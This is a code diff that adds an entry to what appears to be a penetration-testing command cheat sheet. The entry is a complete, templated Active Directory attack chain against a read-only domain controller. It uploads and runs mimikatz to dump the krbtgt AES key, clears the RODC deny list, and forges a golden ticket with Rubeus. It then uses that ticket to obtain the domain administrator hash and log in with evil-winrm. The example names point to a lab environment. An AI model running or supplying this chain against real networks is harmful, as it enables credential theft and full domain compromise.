@@ -412,6 +412,64 @@ psexec.py -k '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -dc-ip {{RHOST}}
 `
             },
             {
+                "title": "Golden ticket attack - RODC",
+                "explanation": "Use multiple tools to generate a golden ticket for a RODC, and retrieve the administrator hash",
+                "language": bash,
+                "command": "# Golden ticket attack - RODC",
+                "command_variation": `##### REQUIREMENTS:
+# - Administrative access to the RODC
+# - AES256_hmac hash of the krbtgt account (krbtgt_xxxx) on the RODC
+# - Permissions to clear the RODCs deny list and add the administrator user to the allow list of the RODC
+# - Domain SID
+# - RODC number
+
+##### DESCRIPTION
+# A golden ticket attack on a RODC is a bit different than a normal golden ticket attack, since you need to first clear the deny list of the RODC and add the administrator user to the allow list of the RODC. Then you can forge a golden ticket for the RODC and retrieve the administrator hash by requesting a TGS ticket for the krbtgt service.
+
+##### REFERENCE:
+https://www.thehacker.recipes/ad/movement/kerberos/forged-tickets/rodc-golden-tickets
+https://www.thehacker.recipes/ad/movement/credentials/dumping/kerberos-key-list
+
+##### START exploitation
+
+# set the .ccache file of the RODC admin account
+export KRB5CCNAME=administrator@cifs_RODC01.garfield.htb@GARFIELD.HTB.ccache
+
+# 1. using nxc, upload mimikatz
+nxc smb RODC01.{{DOMAIN}}.{{ROOTDNS}} -k --use-kcache --put-file mimikatz.exe '/users/administrator/desktop/mimikatz.exe'
+
+# 2. execute the mimikatz module 'lsa /inject' and take note of the krbtgt_xxxx AES256_hmac hash
+nxc smb RODC01.{{DOMAIN}}.{{ROOTDNS}} -k --use-kcache -x 'C:\\Users\\Administrator\\desktop\\mimikatz.exe "privilege::debug" "lsadump::lsa /inject" exit'
+
+# 3. hash retrieved for the krbtgt_xxxx, account (RODCX), For example:
+aes256_hmac       (4096) : d6c93cbe006372adb8403630f9e86594f52c8105a52f9b21fef62e9c7a75e240
+
+# 4. clear the 'msDS-NeverRevealGroup' object and add the administrator object tot the 'msDS-RevealOnDemandGroup'. Then check the values
+# msDS-NeverRevealGroup - The RODC's deny list: principals whose credentials are never allowed to be cached. Takes precedence over the allow list.
+# msDS-RevealOnDemandGroup - The RODC's allow list: principals whose credentials are allowed to be cached for local authentication.
+Set-ADcomputer RODC01 -Clear msDS-NeverRevealGroup
+Set-ADComputer RODC01 -Add @{'msDS-RevealOnDemandGroup' = 'CN=Administrator,CN=Users,DC={{DOMAIN}},DC={{ROOTDNS}}'}
+Get-ADComputer RODC01 -Properties msDS-RevealOnDemandGroup,msDS-NeverRevealGroup
+
+# 5. upload rubeus.exe on a domain-joined computer (use rubeus 4.7 or above) - https://github.com/r3motecontrol/Ghostpack-CompiledBinaries
+nxc smb {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -k --use-kcache --put-file Rubeus.exe '/users/administrator/desktop/rubeus.exe'
+
+# 6. forge a RODC golden ticket using the krbtgt_xxxx file hash, and save the ticket as a .kirbi file
+.\\Rubeus.exe golden /rodcNumber:<KRBTGT_NUMBER> /flags:forwardable,renewable,enc_pa_rep /nowrap /outfile:ticket.kirbi /aes256:<KRBTGT_HMAC_256_AES_KEY> /user:Administrator /id:500 /domain:{{DOMAIN}}.{{ROOTDNS}} /sid:{{DOMAIN-SID}}
+
+# 7. request the administrator hash
+.\\Rubeus.exe asktgs /enctype:aes256 /keyList /service:krbtgt/{{DOMAIN}}.{{ROOTDNS}} /dc:{{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} /ticket:generated_ticket_.kirbi /nowrap
+
+# Administrator hash EXAMPLE
+2B576ACBE6BCFDA7294D6BD18041B8FE
+
+# 8. once the administrator hash is retrieved, you can use other tools like evil-winrm or psexec.py to logon to the domain controller as "administrator" user
+evil-winrm -i {{RHOST}} -u {{USERNAME}} -H {{HASH}}
+
+##### END exploitation
+`
+            },
+            {
                 "title": "PTT (pass the ticket attack)",
                 "explanation": "use PTT (pass the ticket) to authenticate with a forged Kerberos ticket in an Active Directory environment.",
                 "language": bash,
